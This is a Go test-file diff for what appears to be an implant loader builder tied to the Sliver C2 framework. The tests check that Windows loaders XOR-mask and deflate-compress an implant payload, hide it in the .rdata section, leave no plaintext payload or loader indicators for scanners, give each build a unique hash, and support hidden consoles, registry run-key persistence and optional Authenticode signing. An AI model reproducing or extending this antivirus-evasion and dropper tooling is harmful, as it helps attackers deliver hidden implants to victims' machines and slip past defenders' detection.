@@ -2,14 +2,19 @@ package loader
 
 import (
 	"bytes"
+	"compress/flate"
 	"context"
+	"crypto/rand"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/hex"
+	"encoding/json"
 	"errors"
+	"io"
 	"os"
 	"os/exec"
+	"path/filepath"
 	"runtime"
 	"strconv"
 	"strings"
@@ -279,6 +284,7 @@ func TestBuildLinuxAndWindows(t *testing.T) {
 
 	win, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "twin", HideConsole: true, Persistence: "runkey_hkcu", XORKey: "k"})
 	if err != nil {
+		skipIfNoMingw(t, err)
 		t.Fatalf("windows build: %v", err)
 	}
 	wraw, err := base64.StdEncoding.DecodeString(win.DataB64)
@@ -295,6 +301,413 @@ func TestBuildLinuxAndWindows(t *testing.T) {
 		t.Fatalf("flags not echoed: %+v", win)
 	}
 	assertNoLoaderIOCs(t, wraw, win.Engine)
+}
+
+// skipIfNoMingw turns a missing Windows cross-compiler into a skip so macOS dev
+// boxes stay green. CI installs gcc-mingw-w64-x86-64, so there the Windows loader
+// tests really run.
+// Compression must actually shrink the first drop: the loader embeds a raw-deflate
+// stream (Go loader: compress/flate; MinGW overlay: vendored tinfl) and inflates
+// it in memory. Go's own test binary is a good stand-in for a Go implant's entropy.
+func TestBuildCompressesPayload(t *testing.T) {
+	self, err := os.Executable()
+	if err != nil {
+		t.Skip(err)
+	}
+	payload, err := os.ReadFile(self)
+	if err != nil || len(payload) < 1<<20 {
+		t.Skipf("no usable payload: %v", err)
+	}
+	// Both engines: Go loader everywhere, MinGW C stub when the cross-compiler
+	// exists (CI installs it, so the C path is covered there).
+	for _, forceGo := range []bool{true, false} {
+		name := "mingw-c"
+		if forceGo {
+			name = "go"
+		}
+		plain, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", HideConsole: true, NoCompress: true, ForceGo: forceGo})
+		if err != nil {
+			if forceGo {
+				t.Skip(err)
+			}
+			t.Logf("%s engine unavailable: %v", name, err)
+			continue
+		}
+		packed, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", HideConsole: true, ForceGo: forceGo})
+		if err != nil {
+			t.Fatalf("%s compressed build failed: %v", name, err)
+		}
+		ratio := float64(packed.Size) / float64(plain.Size)
+		t.Logf("%s: payload=%d plain_loader=%d compressed_loader=%d (%.1f%%) engine=%s",
+			name, len(payload), plain.Size, packed.Size, ratio*100, packed.Engine)
+		if packed.Size >= plain.Size*3/4 {
+			t.Fatalf("%s compressed loader is %d bytes, plain %d — deflate did not take effect", name, packed.Size, plain.Size)
+		}
+		if packed.PayloadSize != len(payload) {
+			t.Fatalf("%s payload size = %d, want %d", name, packed.PayloadSize, len(payload))
+		}
+		if packed.Size >= len(payload) {
+			t.Fatalf("%s loader is bigger than the payload (%d >= %d)", name, packed.Size, len(payload))
+		}
+	}
+}
+
+// The generated Windows Go loader must inflate what prepareEmbed produced.
+func TestEmbeddedPayloadRoundTrip(t *testing.T) {
+	payload := bytes.Repeat([]byte("sliver-ui loader payload; "), 8000) // ~200 KiB, compressible
+	key := "0123456789ABCDEF"
+	opts := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", XORKey: key}
+	if err := opts.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&opts)
+	if err := prepareEmbed(&opts); err != nil {
+		t.Fatal(err)
+	}
+	if !opts.compressed || len(opts.embedBlob) == 0 {
+		t.Fatal("prepareEmbed did not compress a compressible payload")
+	}
+	if opts.rawLen != len(payload) {
+		t.Fatalf("rawLen = %d, want %d", opts.rawLen, len(payload))
+	}
+	// Mirror of the generated loader: XOR-mask off, then inflate.
+	src := make([]byte, len(opts.embedBlob))
+	copy(src, opts.embedBlob)
+	xorInPlace(src, []byte(combinedXORKey(opts)))
+	r := flate.NewReader(bytes.NewReader(src))
+	defer r.Close()
+	plain, err := io.ReadAll(r)
+	if err != nil {
+		t.Fatalf("inflate: %v", err)
+	}
+	if !bytes.Equal(plain, payload) {
+		t.Fatalf("round trip mismatch: %d != %d bytes", len(plain), len(payload))
+	}
+}
+
+// Tiny or already-compressed payloads stay plain (no deflate regression).
+func TestPrepareEmbedSkipsUnprofitable(t *testing.T) {
+	tiny := Options{Payload: []byte("short"), GOOS: "windows", GOARCH: "amd64"}
+	if err := tiny.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&tiny)
+	if err := prepareEmbed(&tiny); err != nil {
+		t.Fatal(err)
+	}
+	if tiny.compressed {
+		t.Fatal("tiny payload must not be compressed")
+	}
+
+	random := make([]byte, 64<<10)
+	if _, err := rand.Read(random); err != nil {
+		t.Fatal(err)
+	}
+	incompressible := Options{Payload: random, GOOS: "windows", GOARCH: "amd64"}
+	if err := incompressible.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&incompressible)
+	if err := prepareEmbed(&incompressible); err != nil {
+		t.Fatal(err)
+	}
+	if incompressible.compressed {
+		t.Fatal("incompressible payload must stay plain")
+	}
+}
+
+// The stub inflates with vendored tinfl; verify it decodes exactly what Go's
+// compress/flate produced (host cc/clang; skipped when no compiler is present).
+func TestTinflMatchesGoDeflate(t *testing.T) {
+	cc, err := exec.LookPath("cc")
+	if err != nil {
+		if cc, err = exec.LookPath("clang"); err != nil {
+			t.Skip("no host C compiler")
+		}
+	}
+	payload := make([]byte, 0, 300<<10)
+	for i := 0; i < 6000; i++ {
+		payload = append(payload, []byte("tinfl round trip; go implants are text-heavy\x00")...)
+	}
+	payload = append(payload, randBytes(8<<10)...)
+
+	var deflated bytes.Buffer
+	w, err := flate.NewWriter(&deflated, flate.BestCompression)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := w.Write(payload); err != nil {
+		t.Fatal(err)
+	}
+	if err := w.Close(); err != nil {
+		t.Fatal(err)
+	}
+
+	dir := t.TempDir()
+	if err := writeMiniz(dir); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, "in.bin"), deflated.Bytes(), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	harness := `#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include "miniz.h"
+int main(int argc, char **argv) {
+	FILE *f; long n; unsigned char *in; size_t raw_n, got; unsigned char *out;
+	if (argc < 5) return 9;
+	f = fopen(argv[1], "rb"); if (!f) return 1;
+	fseek(f, 0, SEEK_END); n = ftell(f); fseek(f, 0, SEEK_SET);
+	in = (unsigned char *)malloc((size_t)n);
+	if (!in || fread(in, 1, (size_t)n, f) != (size_t)n) return 2;
+	fclose(f);
+	raw_n = (size_t)strtoul(argv[3], NULL, 10);
+	out = (unsigned char *)malloc(raw_n ? raw_n : 1);
+	if (!out) return 3;
+	got = tinfl_decompress_mem_to_mem(out, raw_n, in, (size_t)n, TINFL_FLAG_USING_NON_WRAPPING_OUTPUT_BUF);
+	if (got != raw_n) return 4;
+	f = fopen(argv[2], "wb"); if (!f) return 5;
+	if (fwrite(out, 1, raw_n, f) != raw_n) return 6;
+	fclose(f);
+	return 0;
+}
+`
+	if err := os.WriteFile(filepath.Join(dir, "harness.c"), []byte(harness), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	bin := filepath.Join(dir, "harness")
+	build := exec.Command(cc, "-O2", "-I", dir, "-o", bin, "harness.c", "miniz_tinfl.c", "-lm")
+	build.Dir = dir
+	if out, err := build.CombinedOutput(); err != nil {
+		t.Fatalf("harness compile: %v\n%s", err, out)
+	}
+	run := exec.Command(bin, filepath.Join(dir, "in.bin"), filepath.Join(dir, "out.bin"), strconv.Itoa(len(payload)), "0")
+	if out, err := run.CombinedOutput(); err != nil {
+		t.Fatalf("harness run: %v\n%s", err, out)
+	}
+	got, err := os.ReadFile(filepath.Join(dir, "out.bin"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !bytes.Equal(got, payload) {
+		t.Fatalf("tinfl output mismatch: %d bytes vs %d expected", len(got), len(payload))
+	}
+	t.Logf("tinfl decoded %d bytes (deflate %d bytes, %.1f%%)", len(got), deflated.Len(), float64(deflated.Len())*100/float64(len(payload)))
+}
+
+// Trailer v2 layout must match what the C stub scans: XOR(deflate) || u64le(cmp)
+// || u64le(raw) || magic8, with the raw length only present for compressed builds.
+func TestOverlayTrailerLayout(t *testing.T) {
+	payload := bytes.Repeat([]byte("overlay trailer; "), 5000)
+	opts := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", XORKey: "0123456789ABCDEF"}
+	if err := opts.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&opts)
+	if err := prepareEmbed(&opts); err != nil {
+		t.Fatal(err)
+	}
+	if !opts.compressed {
+		t.Fatal("payload should compress")
+	}
+	tr := overlayTrailer(opts)
+	stub := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", XORKey: "0123456789ABCDEF", NoCompress: true}
+	if err := stub.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&stub)
+	if err := prepareEmbed(&stub); err != nil {
+		t.Fatal(err)
+	}
+	plain := overlayTrailer(stub)
+
+	// v2: footer is 24 bytes.
+	if len(tr) != len(opts.embedBlob)+24 {
+		t.Fatalf("v2 trailer = %d bytes, want blob(%d)+24", len(tr), len(opts.embedBlob))
+	}
+	cmpLen := binary.LittleEndian.Uint64(tr[len(tr)-24:])
+	rawLen := binary.LittleEndian.Uint64(tr[len(tr)-16:])
+	if cmpLen != uint64(len(opts.embedBlob)) || rawLen != uint64(len(payload)) {
+		t.Fatalf("footer cmp=%d raw=%d, want %d/%d", cmpLen, rawLen, len(opts.embedBlob), len(payload))
+	}
+	if !bytes.Equal(tr[len(tr)-8:], overlayMagic(opts)) {
+		t.Fatal("magic mismatch at the end of the v2 trailer")
+	}
+	// v1 (uncompressed): footer is 16 bytes with the magic at 8.
+	if len(plain) != len(payload)+16 {
+		t.Fatalf("v1 trailer = %d bytes, want payload(%d)+16", len(plain), len(payload))
+	}
+	if !bytes.Equal(plain[len(plain)-8:], overlayMagic(stub)) {
+		t.Fatal("magic mismatch at the end of the v1 trailer")
+	}
+}
+
+// Dump the generated MinGW C stub so a container with the cross-compiler can
+// build it and report the real first-drop size. Not part of the normal suite:
+//
+//	SLIVER_LOADER_C_OUT=/tmp/cstub SLIVER_LOADER_C_PAYLOAD=/tmp/sc.bin \
+//	  go test ./internal/loader -run TestDumpCSource
+func TestDumpCSource(t *testing.T) {
+	dir := os.Getenv("SLIVER_LOADER_C_OUT")
+	if dir == "" {
+		t.Skip("set SLIVER_LOADER_C_OUT to dump the C stub")
+	}
+	payload, err := os.ReadFile(os.Getenv("SLIVER_LOADER_C_PAYLOAD"))
+	if err != nil {
+		t.Skipf("payload: %v", err)
+	}
+	opts := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", HideConsole: true}
+	if err := opts.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&opts)
+	if err := prepareEmbed(&opts); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		t.Fatal(err)
+	}
+	// Default dump = section packing (no overlay). SLIVER_LOADER_C_MODE=overlay
+	// dumps the legacy trailer variant for comparison.
+	section := os.Getenv("SLIVER_LOADER_C_MODE") != "overlay"
+	if section {
+		if err := os.WriteFile(filepath.Join(dir, "main.c"), []byte(windowsMemSectionSource(opts)), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		blob := opts.embedBlob
+		if blob == nil {
+			blob = xorCopy(opts.Payload, combinedXORKey(opts))
+		}
+		if err := os.WriteFile(filepath.Join(dir, "cfg.dat"), blob, 0o600); err != nil {
+			t.Fatal(err)
+		}
+		noise := opts.Noise
+		if len(noise) > 1536 {
+			noise = noise[:1536]
+		}
+		if err := os.WriteFile(filepath.Join(dir, "n.bin"), noise, 0o600); err != nil {
+			t.Fatal(err)
+		}
+	} else {
+		if err := os.WriteFile(filepath.Join(dir, "main.c"), []byte(windowsMemOverlaySource(opts)), 0o644); err != nil {
+			t.Fatal(err)
+		}
+		tr := overlayTrailer(opts)
+		if err := os.WriteFile(filepath.Join(dir, "trailer.bin"), tr, 0o644); err != nil {
+			t.Fatal(err)
+		}
+	}
+	if err := writeMiniz(dir); err != nil {
+		t.Fatal(err)
+	}
+	meta := map[string]any{
+		"compressed": opts.compressed,
+		"packing":    map[bool]string{true: "section", false: "overlay"}[section],
+		"payload":    len(payload),
+		"blob":       len(opts.embedBlob),
+		"compiler":   mingwCC(opts.GOARCH),
+		"link":       "-lkernel32 -luser32 -ladvapi32 -lshell32 -lole32 -luuid",
+	}
+	raw, _ := json.MarshalIndent(meta, "", "  ")
+	if err := os.WriteFile(filepath.Join(dir, "meta.json"), raw, 0o644); err != nil {
+		t.Fatal(err)
+	}
+	t.Logf("wrote %s (%d payload, %d blob, packing=%v)", dir, len(payload), len(opts.embedBlob), section)
+}
+
+// Section packing is the default MinGW layout: the payload lives in .rdata via
+// .incbin, so the stub has no overlay to read and no file I/O at all.
+func TestMemSectionSourceHasNoOverlayPath(t *testing.T) {
+	payload := bytes.Repeat([]byte("section packed payload; "), 4000)
+	opts := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", XORKey: "0123456789ABCDEF", HideConsole: true}
+	if err := opts.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&opts)
+	if err := prepareEmbed(&opts); err != nil {
+		t.Fatal(err)
+	}
+	if !opts.compressed {
+		t.Fatal("payload should compress")
+	}
+	src := windowsMemSectionSource(opts)
+
+	for _, want := range []string{
+		".incbin",
+		`\"cfg.dat\"`,
+		`\"n.bin\"`,
+		"BLOB_N " + strconv.Itoa(len(opts.embedBlob)),
+		"RAW_N " + strconv.Itoa(len(payload)),
+		"tinfl_decompress_mem_to_mem",
+		"VirtualProtect",
+	} {
+		if !strings.Contains(src, want) {
+			t.Errorf("section stub is missing %q", want)
+		}
+	}
+	// No overlay reader: no file handles, no PE header walk, no footer magic.
+	for _, bad := range []string{
+		"CreateFileW", "ReadFile", "SetFilePointer", "GetModuleFileNameW",
+		"overlay_region_end", "overlay_magic", "FOOT_N",
+	} {
+		if strings.Contains(src, bad) {
+			t.Errorf("section stub still contains overlay code %q", bad)
+		}
+	}
+}
+
+// Uncompressed section builds still embed the XOR'd payload and skip the RAW_N
+// size constant (nothing to inflate).
+func TestMemSectionSourceNoCompress(t *testing.T) {
+	payload := bytes.Repeat([]byte{0x41}, 8192)
+	opts := Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", XORKey: "0123456789ABCDEF", NoCompress: true}
+	if err := opts.Normalize(); err != nil {
+		t.Fatal(err)
+	}
+	mintUniqueness(&opts)
+	if err := prepareEmbed(&opts); err != nil {
+		t.Fatal(err)
+	}
+	if opts.compressed {
+		t.Fatal("NoCompress must not deflate")
+	}
+	src := windowsMemSectionSource(opts)
+	// The inflate branch must be compiled out: no miniz include, HAVE_DEFLATE 0.
+	if strings.Contains(src, `#include "miniz.h"`) {
+		t.Fatal("uncompressed section stub must not include miniz")
+	}
+	if !strings.Contains(src, "#define HAVE_DEFLATE 0") {
+		t.Fatal("uncompressed section stub must set HAVE_DEFLATE 0")
+	}
+	if !strings.Contains(src, "#define BLOB_N "+strconv.Itoa(len(payload))) {
+		t.Fatalf("BLOB_N should be the raw payload length:\n%s", src[:600])
+	}
+}
+
+// EmbedMode is validated in Normalize so the API returns 400 instead of
+// silently building something the operator did not ask for.
+func TestEmbedModeNormalize(t *testing.T) {
+	base := func(mode string) Options {
+		return Options{Payload: []byte("x"), GOOS: "windows", GOARCH: "amd64", EmbedMode: mode}
+	}
+	for _, ok := range []string{"", "section", "overlay", "SECTION", " Overlay "} {
+		o := base(ok)
+		if err := o.Normalize(); err != nil {
+			t.Errorf("mode %q rejected: %v", ok, err)
+		}
+	}
+	o := base("packer")
+	if err := o.Normalize(); err == nil {
+		t.Fatal("unknown embed_mode must be rejected")
+	}
+}
+
+func skipIfNoMingw(t *testing.T, err error) {
+	t.Helper()
+	if err != nil && strings.Contains(err.Error(), "mingw32-gcc not found") {
+		t.Skipf("mingw cross-compiler missing on this host: %v", err)
+	}
 }
 
 func utf16LE(s string) []byte {
@@ -337,6 +750,7 @@ func TestWindowsPEEncryptsPayload(t *testing.T) {
 	payload := append(bytesRepeat(0x41, 128), marker...)
 	res, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "encwin", HideConsole: true})
 	if err != nil {
+		skipIfNoMingw(t, err)
 		t.Fatalf("windows build: %v", err)
 	}
 	raw, err := base64.StdEncoding.DecodeString(res.DataB64)
@@ -419,7 +833,7 @@ func TestBuildMemOverlayUniqueHash(t *testing.T) {
 	if _, err := lookMingw("amd64"); err != nil {
 		t.Skip(err)
 	}
-	// Non-PE shellcode-shaped blob — default AV path (no disk drop).
+	// Non-PE shellcode-shaped blob — the legacy overlay host (embed_mode=overlay).
 	payload := make([]byte, 256)
 	for i := range payload {
 		payload[i] = byte(0x90 + (i % 7))
@@ -429,7 +843,7 @@ func TestBuildMemOverlayUniqueHash(t *testing.T) {
 	a, err := Build(Options{
 		Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "mem1",
 		HideConsole: false, Persistence: PersistOff, XORKey: key,
-		SignAuthenticode: &signOff,
+		EmbedMode: "overlay", SignAuthenticode: &signOff,
 	})
 	if err != nil {
 		t.Fatalf("build1: %v", err)
@@ -437,13 +851,16 @@ func TestBuildMemOverlayUniqueHash(t *testing.T) {
 	b, err := Build(Options{
 		Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "mem2",
 		HideConsole: false, Persistence: PersistOff, XORKey: key,
-		SignAuthenticode: &signOff,
+		EmbedMode: "overlay", SignAuthenticode: &signOff,
 	})
 	if err != nil {
 		t.Fatalf("build2: %v", err)
 	}
 	if a.Engine != "mingw-c-mem" || b.Engine != "mingw-c-mem" {
 		t.Fatalf("engine=%q/%q want mingw-c-mem", a.Engine, b.Engine)
+	}
+	if a.Packing != "overlay" || b.Packing != "overlay" {
+		t.Fatalf("packing=%q/%q want overlay", a.Packing, b.Packing)
 	}
 	if a.DllFilename != "" || b.DllFilename != "" {
 		t.Fatal("mem overlay must not advertise a sibling DLL filename")
@@ -453,6 +870,126 @@ func TestBuildMemOverlayUniqueHash(t *testing.T) {
 		t.Fatal("mem overlay builds with same operator key produced identical SHA-256")
 	}
 	assertDiskDLLTrailerFindable(t, ra)
+}
+
+// peLastSectionEnd returns the highest RawPointer+RawSize across sections: with
+// section packing the file must end there (an Authenticode cert table, which is
+// referenced from the optional header, is the only legal thing after it).
+func peSectionSpan(t *testing.T, pe []byte) (end int, certOff int) {
+	t.Helper()
+	if len(pe) < 0x40 || pe[0] != 'M' || pe[1] != 'Z' {
+		t.Fatal("not an MZ image")
+	}
+	e := int(binary.LittleEndian.Uint32(pe[0x3c:]))
+	if e+24+2 > len(pe) {
+		t.Fatal("truncated PE header")
+	}
+	nsec := int(binary.LittleEndian.Uint16(pe[e+6:]))
+	optsz := int(binary.LittleEndian.Uint16(pe[e+20:]))
+	omagic := binary.LittleEndian.Uint16(pe[e+24:])
+	dd := e + 24 + 112
+	if omagic == 0x10b {
+		dd = e + 24 + 96
+	}
+	if dd+4*8+4 <= len(pe) {
+		certOff = int(binary.LittleEndian.Uint32(pe[dd+4*8:]))
+	}
+	base := e + 24 + optsz
+	for i := 0; i < nsec; i++ {
+		o := base + i*40
+		if o+40 > len(pe) {
+			t.Fatalf("section table truncated at %d", i)
+		}
+		rawSz := int(binary.LittleEndian.Uint32(pe[o+16:]))
+		rawPtr := int(binary.LittleEndian.Uint32(pe[o+20:]))
+		if rawSz == 0 {
+			continue
+		}
+		if rawPtr+rawSz > end {
+			end = rawPtr + rawSz
+		}
+	}
+	return end, certOff
+}
+
+// sectionTestPayload is deterministic and deliberately low-entropy (4 bits
+// per byte), so deflate shrinks it ~2x: big enough to prove the blob landed in
+// .rdata, small enough to prove the first drop is smaller than the raw payload.
+// A trivially compressible fixture (repeated text) would shrink to a few
+// hundred bytes and make the ".rdata holds the payload" check meaningless.
+func sectionTestPayload(n int) []byte {
+	out := make([]byte, n)
+	const alphabet = "0123456789abcdef"
+	x := uint32(0x9e3779b9)
+	for i := range out {
+		// xorshift32: no imports, stable across Go versions.
+		x ^= x << 13
+		x ^= x >> 17
+		x ^= x << 5
+		out[i] = alphabet[x&0xf]
+	}
+	return out
+}
+
+// The default MinGW build must have no PE overlay: the payload lives in .rdata,
+// so the file ends at the last section (unlike the overlay mode).
+func TestBuildMemSectionNoOverlay(t *testing.T) {
+	if _, err := lookMingw("amd64"); err != nil {
+		t.Skip(err)
+	}
+	payload := sectionTestPayload(440000)
+	signOff := false
+	res, err := Build(Options{
+		Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "sect",
+		HideConsole: true, Persistence: PersistOff, SignAuthenticode: &signOff,
+	})
+	if err != nil {
+		t.Fatalf("build: %v", err)
+	}
+	if res.Engine != "mingw-c-mem" {
+		t.Fatalf("engine=%q want mingw-c-mem", res.Engine)
+	}
+	if res.Packing != "section" {
+		t.Fatalf("packing=%q want section", res.Packing)
+	}
+	pe := decodeResult(t, res)
+	end, _ := peSectionSpan(t, pe)
+	if end != len(pe) {
+		t.Fatalf("section-packed file has %d bytes after the last section (overlay)", len(pe)-end)
+	}
+	// .rdata must be big enough to hold the compressed payload...
+	if got := peSectionRawSize(t, pe, ".rdata"); got < len(payload)/3 {
+		t.Fatalf(".rdata raw size %d cannot hold the deflated payload (%d raw)", got, len(payload))
+	}
+	// ...and the payload must not be in the clear anywhere in the image.
+	if bytes.Contains(pe, payload[:96]) {
+		t.Fatal("section-packed loader contains plaintext payload")
+	}
+	if len(pe) >= len(payload) {
+		t.Fatalf("loader (%d) must be smaller than the payload (%d)", len(pe), len(payload))
+	}
+	assertNoLoaderIOCs(t, pe, res.Engine)
+	if bytes.Contains(pe, []byte("CreateFileW")) || bytes.Contains(pe, []byte("ReadFile")) {
+		t.Fatal("section stub must not import overlay file I/O")
+	}
+}
+
+// peSectionRawSize returns the on-disk size of a named section (0 when absent).
+func peSectionRawSize(t *testing.T, pe []byte, name string) int {
+	t.Helper()
+	e := int(binary.LittleEndian.Uint32(pe[0x3c:]))
+	nsec := int(binary.LittleEndian.Uint16(pe[e+6:]))
+	optsz := int(binary.LittleEndian.Uint16(pe[e+20:]))
+	base := e + 24 + optsz
+	for i := 0; i < nsec; i++ {
+		o := base + i*40
+		raw := pe[o : o+8]
+		raw = bytes.TrimRight(raw, "\x00")
+		if string(raw) == name {
+			return int(binary.LittleEndian.Uint32(pe[o+16:]))
+		}
+	}
+	return 0
 }
 
 // assertDiskDLLTrailerFindable mirrors extract_overlay: from Authenticode
@@ -509,10 +1046,12 @@ func TestBuildAlwaysUniqueHash(t *testing.T) {
 	const key = "same-operator-key"
 	win1, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "uniq1", HideConsole: true, XORKey: key})
 	if err != nil {
+		skipIfNoMingw(t, err)
 		t.Fatalf("win1: %v", err)
 	}
 	win2, err := Build(Options{Payload: payload, GOOS: "windows", GOARCH: "amd64", Name: "uniq2", HideConsole: true, XORKey: key})
 	if err != nil {
+		skipIfNoMingw(t, err)
 		t.Fatalf("win2: %v", err)
 	}
 	w1, w2 := decodeResult(t, win1), decodeResult(t, win2)
